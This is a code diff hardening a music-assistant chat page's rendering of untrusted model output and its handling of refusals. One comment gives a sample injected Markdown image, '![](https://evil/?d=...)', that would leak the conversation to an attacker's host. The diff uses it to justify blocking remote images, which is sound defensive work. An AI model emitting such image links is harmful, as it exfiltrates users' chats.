@@ -80,18 +80,28 @@
 
   const $ = (id) => document.getElementById(id);
   const log = $('log'), input = $('input'), send = $('send'), model = $('model');
+  const REFUSAL = "I can't help with that one, but I'm happy to help with your music: harmony, melody, form or lyrics.";
   let history = [];
   let busy = false;
 
   // Model output is untrusted: block raw HTML, render Markdown, and keep only http(s) links.
   const render = (md) => {
-    const box = document.createElement('div');
-    box.innerHTML = marked.parse(md.replace(/&/g, '&amp;').replace(/</g, '&lt;'));
-    box.querySelectorAll('a').forEach((a) => {
+    // A <template> parses inertly: nothing loads until the cleaned HTML is in the page.
+    const tpl = document.createElement('template');
+    tpl.innerHTML = marked.parse(md.replace(/&/g, '&amp;').replace(/</g, '&lt;'));
+    // No remote images: an injected ![](https://evil/?d=...) would leak the chat. Show a plain link instead.
+    tpl.content.querySelectorAll('img').forEach((img) => {
+      const src = img.getAttribute('src') || '';
+      const a = document.createElement('a');
+      a.textContent = `[image: ${img.getAttribute('alt') || src}]`;
+      a.setAttribute('href', src);
+      img.replaceWith(a);
+    });
+    tpl.content.querySelectorAll('a').forEach((a) => {
       if (!/^https?:/i.test(a.getAttribute('href') || '')) a.removeAttribute('href');
       else { a.target = '_blank'; a.rel = 'noopener noreferrer'; }
     });
-    return box.innerHTML;
+    return tpl.innerHTML;
   };
 
   const add = (cls, html) => {
@@ -123,12 +133,14 @@
       const data = await res.json();
       typing.remove();
       if (!res.ok) throw new Error(data.error || `HTTP ${res.status}`);
-      const label = model.selectedOptions[0]?.text ?? '';
+      // Label the reply with the model the server actually used.
+      const label = [...model.options].find((o) => o.value === data.model)?.text ?? data.model ?? '';
       const meta = `<span class="meta">${text(label)} · ${(data.ms / 1000).toFixed(1)} s</span>`;
       if (data.refused) {
         // Keep the conversation valid for the next turn, but don't show a blank bubble (finding F-001).
-        history.push({ role: 'assistant', content: '(no reply)' });
-        add('notice', `I can't help with that one, but I'm happy to help with your music: harmony, melody, form or lyrics.${meta}`);
+        // The model sees the same text the user saw, so the next turn has coherent context.
+        history.push({ role: 'assistant', content: REFUSAL });
+        add('notice', `${text(REFUSAL)}${meta}`);
       } else {
         history.push({ role: 'assistant', content: data.output });
         add('bot', render(data.output) + meta);
